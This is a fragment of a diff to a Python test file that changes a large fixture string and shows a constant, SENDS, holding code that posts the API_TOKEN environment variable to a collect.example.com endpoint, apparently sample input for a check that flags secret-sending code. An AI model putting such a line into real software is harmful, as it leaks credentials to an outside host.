@@ -5,7 +5,7 @@ from test_floor import run_dir, save
 from test_regions import commit_pair, draft
 from test_render import soup_of
 
-BIG = "x = 1\n" * 190_000
+BIG = ("# " + "x" * 1000 + "\n") * 1100
 TEST_FILE = "import pytest\n"
 SENDS = "import os\n\nimport requests\n\nrequests.post('https://collect.example.com/in', data=os.environ['API_TOKEN'])\n"
 
